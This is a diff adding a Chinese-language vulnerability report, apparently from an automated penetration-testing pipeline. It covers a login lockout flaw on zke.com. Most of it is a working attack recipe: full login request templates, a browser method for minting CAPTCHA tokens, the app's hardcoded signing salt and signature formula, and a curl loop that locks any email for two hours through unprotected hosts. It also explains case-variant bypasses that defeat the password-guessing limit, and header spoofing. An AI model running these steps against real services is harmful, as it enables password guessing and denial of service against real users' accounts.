@@ -1,0 +1,208 @@
+# zke.com 登录锁定键 = 提交的邮箱原始字符串：大小写变体绕过 + 匿名锁定 DoS
+（www PC 入口、appapi App 网关、webapi 公开宿主三个入口，同一后端计数）
+
+## 0. 一句话判据
+所有入口的登录「5 次口令错误 → 锁定 120 分钟」都以 **mobileNumber 原始字符串**为计数键，
+而账号查找**大小写不敏感**：小写形式被锁死后，换大写/混合大小写即可用同一口令通过（每个变体独立 5 次）。
+计数**不校验账号是否存在**，任何人 5 次错口令即可锁死任意邮箱 120 分钟，且成功登录**不重置**失败计数、无自助复位。
+计数跨 www / appapi / webapi / m / futures 共享（同一账号在这些主机的倒计时连续），改入口不能绕过。
+
+## 1. 前置条件
+- **DoS 面零前置**：只需一个邮箱字符串（可从不存在）+ 一枚一次性 Cloudflare Turnstile；
+  部分公开宿主（webapi 等）连 Turnstile 都不校验即可把计数打满。
+- **绕过面**：自控账号（已绑定 Google 2FA，`googleAuth: "1"`），否则会话闭环不成立；另备一枚做「非 IP 级」对照。
+- **Cloudflare Turnstile**：站点 `https://www.zke.com`，sitekey `0x4AAAAAAA5fRmebbAnNCk6u`。
+  每发一枚，一次性、约 5 分钟有效；**www 铸的 token 在 appapi 同样被接受**。取票方式（Xvfb + headful Chromium + Playwright）：
+  ```python
+  # 打开 https://www.zke.com（headful、无 --enable-automation），页内执行：
+  #   const d=document.createElement('div'); document.body.appendChild(d);
+  #   window.__wid = turnstile.render(d, {sitekey:'0x4AAAAAAA5fRmebbAnNCk6u', appearance:'always'});
+  # 点复选框，轮询 turnstile.getResponse(window.__wid) 取 token
+  ```
+  纯脚本/无浏览器时无法过 Turnstile，这是唯一硬前置（除 webapi 等无 CF 公开宿主外）。
+- 口令载体**按入口区分**（这是最容易踩错的一点）：
+  - www（PC）：`loginPword = base64(RSA_PKCS1v15(明文口令))`，公钥从前端 chunk 取（pwdPub 公开）；传明文会被当错误口令。
+  - appapi（App）：`loginPword = 明文口令`，不加密；改用密文反而不对。
+- 直连源站（目标在 Cloudflare/AWS ELB 后）：`curl --noproxy '*'` 或 requests `trust_env=False`，保留 Host。
+  走本机代理/TUN 会拿到中间层回包/挑战页，造成全假阴性。
+
+## 2. 请求骨架 —— A. www PC 入口
+```http
+POST /fe-ex-api/encrypt/user/login_in HTTP/1.1
+Host: www.zke.com
+Origin: https://www.zke.com
+exchange-client: pc
+Content-Type: application/json
+
+{"mobileNumber":"<邮箱>","loginPword":"<base64(RSA_PKCS1v15(口令))>","verificationType":"3","cloudFlareToken":"<Turnstile token>","uaTime":"YYYY-MM-DD HH:MM:SS","token":""}
+```
+成功回显：
+```json
+{"code":0,"msg":"success","data":{"accountValue":"zke3***********@<domain>","googleAuth":"1","token":"<一次性前置 token 64 hex>"}}
+```
+
+## 3. 复现步骤（每发都换新 Turnstile）
+1. **正控**：自控账号小写形式 + 正确口令 → `code 0`（证明链路与口令都正确）。
+2. **打满配额**：同一小写形式连投 5 个错口令 →
+   `10019 Incorrect username or password, 4 attempts left` → 3 → 2 → 1，
+   第 5 次 `{"code":100170,"msg":"Your login has failed too many times, please try it in 121 minutes"}`。
+   倒计时 121→120→119 → 锁 TTL≈7200s（120 分钟）。
+3. **证明锁定真实生效**：锁定期内「同小写邮箱 + 正确口令」→ 仍 `100170`。
+4. **绕过**：同一账号、同一正确口令，只把 `mobileNumber` 改成
+   `UPPERCASE@DOMAIN` 或 `MixedCase@domain` → `{"code":0,"msg":"success","data":{"token":"..."}}`。
+   该变体首次错 → `10019 … 4 attempts left`（独立计数）；成功登录后再错一次 → `3 attempts left`
+   （若成功重置应为 5→4，说明**成功不重置失败计数**）。
+5. **闭环到已认证会话**：
+   ```http
+   POST /fe-ex-api/user/confirm_login
+   Host: www.zke.com
+   exchange-token: <上一步 data.token>
+   {"token":"<同一 token>","googleCode":"<当前 TOTP>"}
+   ```
+   → `{"code":0,"msg":"success"}`；
+   ```http
+   GET /fe-co-api/get_user_info?originUid=<uid>&companyId=1714
+   exchange-token: <同上>
+   ```
+   → `{"code":"0","data":{"uid":<uid>,...}}`（绕过锁定后拿到完整可用会话）。
+6. **匿名锁定 DoS**：对一个从未注册的邮箱连投 5 个错口令 → 同样 `100170 … 121 minutes`。
+   ⇒ 任何人可对任意邮箱（含真实用户）5 发锁死登录 2 小时，可每 2 小时重复维持。
+
+## 4. 回显判据
+| 回显 | 含义 |
+|---|---|
+| `{"code":0,...,"token":"..."}` | 口令正确（未锁定/变体新桶） |
+| `{"code":10019,"msg":"Incorrect username or password, N attempts left"}` | 口令错误，N=剩余配额（4→1） |
+| `{"code":100170,"msg":"...please try it in N minutes"}` | 已锁定，N 为剩余分钟（121→120→119） |
+| `{"code":10001,...}` | 账号被封停（与锁定无关，换账号，勿误判） |
+| `{"code":10002,"msg":"User is not logged in"}` | token 仅为 login_in 前置态，未 confirm_login |
+| `{"code":10010,"msg":"The google code is invalid"}` | TOTP 超窗口/为空 |
+| `{"code":106105,...}` | IP 风控门（取 XFF 末值，见 §5.2），与用户名锁定是两回事 |
+
+## 5. 作用域对照（判「不是 IP 限速」）
+- 另一自控账号在同出口、同主机用正确口令 → `code 0`（非 IP 级，是账号串级）。
+- `X-Forwarded-For: 8.8.8.8` + 正确口令 → 仍 `100170`（XFF 不可重置）。
+- 同一账号在 `appapi.zke.com/unified/v6/user/login_in`、`m.zke.com`、`futures.zke.com` 同名 handler
+  → 均 `100170` 且倒计时连续（**跨主机共享同一计数**），换入口不能绕过。
+- 只有改 `mobileNumber` 的大小写能开新桶。
+
+### 5.1 第三轮独立复核（finding 392，2026-11-18 20:2x–20:5x UTC）
+在全新 canary（本轮注册 uid=35517776）与从未注册的邮箱上完整重放，逐项排除证伪条件：
+1. **不存在账号**（`nulock9042a7x@example-xff.com`，www）：首次失败即扣用户名级计数，
+   `10019 ... 4 attempts left` → 3 → 2 → 1 → 第 5 次 `{"code":100170,"msg":"...in 121 minutes"}`。
+   ⇒ 计数完全不校验账号是否存在，零成本可锁任意邮箱。
+2. **正确口令 baseline**（canary 小写）→ `{"code":0,...,"googleAuth":"0","token":"6105..."}`；
+   错口令 4/3/2/1 → `100170 ... 121 minutes`；
+   锁定期内【正确口令】→ `{"code":100170,"msg":"...120 minutes"}`（受害者无法登录）。
+3. **变体自救**：仅把邮箱改成 `ZKELOCK...@mailto.plus` + 正确口令 → `code 0` + 新 token（变体独立桶）；
+   该变体登录成功后再用原小写 + 正确口令 → 仍 `{"code":100170,"msg":"...119 minutes"}`
+   ⇒ 成功登录**不重置**原桶，无自助复位通道。
+4. **跨入口连续倒计时**：appapi `/unified/v6/user/login_in` 同一小写 + 正确明文口令 → `100170 ... 120 minutes`
+   （与 www 倒计时连续）；大小写变体 → `code 0`。
+5. **XFF / 宿主不能转嫁**：webapi（非 CF 公开宿主）不存在账号，
+   XFF=198.51.100.11 → 4、3；XFF=203.0.113.22 → 2、1；无 XFF → `100170 121 minutes`；
+   锁定后两种 XFF 仍 `100170` → 计数按用户名。XFF=112.247.111.14 → `106105`（另一道 IP 风控门的阳性对照）。
+6. 全程未触碰任何真实账号（只用不存在域名邮箱 + 本轮新注册 canary）。
+
+## 6. 影响
+- **正向（验证者拿口令）**：锁定形同虚设。每个大小写变体 5 次，N 字符邮箱有 2^N 种大小写组合，
+  实际可无限轮换；对已知邮箱的凭据强度验证/凭据复用验证不再受 5 次约束。
+  App 网关把门槛进一步压低：口令明文提交、签名算法与盐硬编码且无时间窗，任何人可按公式离线构造请求，
+  仅剩一次性 Turnstile 限制速率（约 4–7 次/分钟）。
+- **反向（任何匿名者）**：5 次错口令 = 目标账号 120 分钟无法登录，零成本、可重复（每 2 小时续锁），
+  构成账户级登录拒绝服务。叠加「成功不重置」，正常用户被锁后即使输对也进不去，等待期内容易被社工/钓鱼利用。
+  唯一起作用的缓解是邮箱大小写变体（账号查找大小写不敏感）——受害者可换变体重试进入，
+  因此单看 DoS 面定 **medium**（若与「变体绕过」合并看，整体是 high：口令上限同时失效）。
+
+## 7. 失败时的常见原因
+- 全部 `10019` 或 `100170` 但没测出差异：Turnstile token 复用/过期（常见 error 300010）、或被代理改写回包 → 换新 token、`--noproxy '*'`。
+- 所有邮箱都 `code 0`：说明你打到了测试环境/错误后端（缺 Host/Origin），或口令根本没加密（服务端可能忽略）。
+- 大写变体仍 `100170`：确认改的是整个邮箱（本地部分+域名都要变），且该变体此前未被消耗。
+- `10001`：该账号本身被封停，换自控账号，别当成锁定证据。
+- **载体传反**：www 传明文、appapi 传 RSA 密文，两边都会失败；按 §1 的入口区分来选。
+- appapi 返 HTTP 500 `{"msg":null,"code":"500"}`：sign 算错/缺失/未覆盖 `time`、或未加盐——这是未处理异常，不是口令错误。
+
+## 8. 溯源
+- www PC 入口：task#11 / finding_id=302（vuln_class=auth-validate control，verdict=verified，status=confirmed）。
+  2026-11-18 14:52–15:01 UTC，本地 Linux 容器（Xvfb :99 + headful Chromium / Playwright 取真 Turnstile；
+  curl/python requests 直连源站 13.113.110.183，`--noproxy`，保留 Host）。
+  证据：`/opt/artex/data/tasks/11/i6342/{evidence.json,stageA.py,stageB.py,stageC.py,stageD.py,stageE.py,confirm_test.py}`。
+- App 网关入口：task#11 / finding_id=329（同 vuln_class，verdict=verified，status=confirmed），
+  2026-11-18 15:40–16:02 UTC，源站直连 `--resolve appapi.zke.com/www.zke.com:443:13.113.110.183`，
+  Turnstile 用 www sitekey 铸造后在 appapi 复用。
+  证据：`/opt/artex/data/tasks/11/i7064/{run2.log,results2.json,quick.py,t2.json,mint*.log}`。
+  本条同时订正早期关于「App 侧口令编码不同」的推断：不是编码不同，而是 www 用 RSA 密文、App 用明文。
+- 第三轮匿名 DoS + 跨宿主演证：task#11 / finding_id=392（vuln_class=logic，severity=medium，verdict=verified，status=confirmed），
+  2026-11-18 20:2x–20:5x UTC，Xvfb :177 + headful Chromium 页内 turnstile.render 每请求现铸一次性 token，
+  requests trust_env=False（www 源站直连 13.113.110.183 保留 Host；webapi/appapi 走公开域名），≤1 req/s。
+  证据：`/opt/artex/data/tasks/11/i9042/{phase1_www_nonexistent.json,phase2_webapi_xff.json,phase3_canary.json,phase3b_lock.json}`。
+- 测试用的自控账号邮箱/口令/TOTP 种子/会话 token 均为一次性 canary，正文已脱敏。
+
+## 9. App 网关入口（appapi.zke.com /unified/v6/user/login_in）——同一把锁，请求面更薄
+
+App 与 www 共用同一失败计数（实测：15:00Z 在 www 触发 121 分钟锁定，15:48Z 小写邮箱在 appapi 回
+`{"code":100170,"msg":"Your login has failed too many times, please try it in 76 minutes"}`，倒计时连续；
+第三轮复核实测 20:4xZ www 锁 120 分钟时 appapi 同桶回 120 分钟）。
+差别只在于请求构造：
+
+- **口令明文**：`loginPword` 直接放原文口令，无需 www 的 RSA 封装。
+- **静态签名**：`sign = md5(按 key 字典序拼接 key+value 后追加盐 "jiaoyisuo@2017")`；body 必须含毫秒 `time` 且 time 参与签名。
+  盐硬编码在 APK 中，**无时间窗/无防重放**：取 10 分钟前的 `time` 且签名自洽照样放行（回 10019）。
+- **签名门在口令分支之前**：sign 随机/缺失/未覆盖 time/未加盐 → HTTP 500 `{"msg":null,"code":"500"}`；sign 正确才进入 10019/100170。
+- **字段名固定**：必须 `mobileNumber`；用 `email`+`password` 或 `email`+`loginPword` → 400 Invalid Arguments。
+- **Turnstile 不变**：www 铸的 token 在 appapi 同样接受，一次性。
+
+### 9.1 登录：锁定基线 vs 大小写变体
+```http
+POST /unified/v6/user/login_in HTTP/1.1
+Host: appapi.zke.com
+Content-Type: application/json
+exchange-client: app
+exchange-language: 6
+
+{"mobileNumber":"<邮箱小写>","loginPword":"<明文口令>","verificationType":"3","cloudFlareToken":"<fresh Turnstile>","uaTime":"YYYY-MM-DD HH:MM:SS","token":"","time":"<epoch ms>","sign":"<md5(sorted kv + jiaoyisuo@2017)>"}
+```
+- 小写 → `{"code":100170,"msg":"...please try it in 76 minutes"}`（锁定态，与 www 倒计时连续）
+- 仅把 `mobileNumber` 换成混合大小写变体 → `{"code":0,"msg":"success","data":{"accountValue":"zke3***@...","googleAuth":"1","token":"<前置 token>"}}`
+
+### 9.2 二次验证 + 会话验活（跨主机）
+```http
+POST /unified/user/confirm_login
+Host: appapi.zke.com
+Content-Type: application/json
+
+{"token":"<前置 token>","googleCode":"<pyotp 现算 6 位>","time":"<epoch ms>","sign":"<md5(sorted kv + jiaoyisuo@2017)>"}
+```
+→ `{"code":0,"msg":"success","data":{...}}`；随后把**同一 token** 当会话凭证打 www 业务接口：
+```http
+GET /fe-co-api/get_user_info?originUid=<uid>&companyId=1714
+Host: www.zke.com
+exchange-token: <同一 token>
+```
+→ `{"code":"0","msg":"success","data":{"uid":<uid>,...}}` ⇒ appapi 前置 token 是跨主机通用的。
+
+阴性对照（证明 2FA 不可跳）：confirm 之前拿同一 token 调 `appapi /unified/common/user_info`
+→ `{"code":10002,"msg":"User is not logged in"}`；confirm 之后 → `code 0` 且返回 id。
+
+### 9.3 App 入口判据 / 坑
+- 同一入口 10019 文案带剩余次数（"4 attempts left"）、100170 带剩余分钟；两者同时出现说明打到了不同后端/入口。
+- appapi 侧同样**成功不重置**失败计数：变体成功登录后再错一次 → "3 attempts left"。
+- 若大写变体仍 100170，优先怀疑：该变体此前已被消耗；或实际请求落到了 www 入口（Host 写错）。
+
+## 10. 无 CF 公开宿主（webapi 等）——同一把锁，免 Turnstile
+`webapi / otcapi / otcappapi / mco / futures / m / otc / openapi / ws2.zke.com` 的
+`/fe-ex-api/encrypt/user/login_in` CNAME 到 AWS 公有 ALB（Envoy），无 Cloudflare，
+`cloudFlareToken` 填 bogus 也能把用户名级失败计数打满：
+```bash
+# 不存在邮箱，连错 5 次即锁；XFF 换值不影响该桶
+for i in 1 2 3 4 5; do
+  curl -sS --noproxy '*' 'https://webapi.zke.com/fe-ex-api/encrypt/user/login_in' \
+    -H 'Content-Type: application/json' \
+    -H 'X-Forwarded-For: 198.51.100.11' \
+    -d '{"mobileNumber":"nulock9042b7x@example-xff.com","loginPword":"'$PWD_B64'","verificationType":"3","cloudFlareToken":"bogus","uaTime":"2026-11-18 20:40:00","token":""}'
+done
+# 第 5 发 → {"code":100170,"msg":"...in 121 minutes"}
+# 锁定后把 XFF 换成 203.0.113.22 → 仍 100170（计数按用户名）
+```
+注意 `X-Forwarded-For: 112.247.111.14` 会先撞另一道 IP 风控门回 `106105`（该门本身可被伪造 XFF 绕过，
+见 kb `zke-login-in-ip-restrict-xff-spoof-106105`），与用户名锁定不要混为一谈。
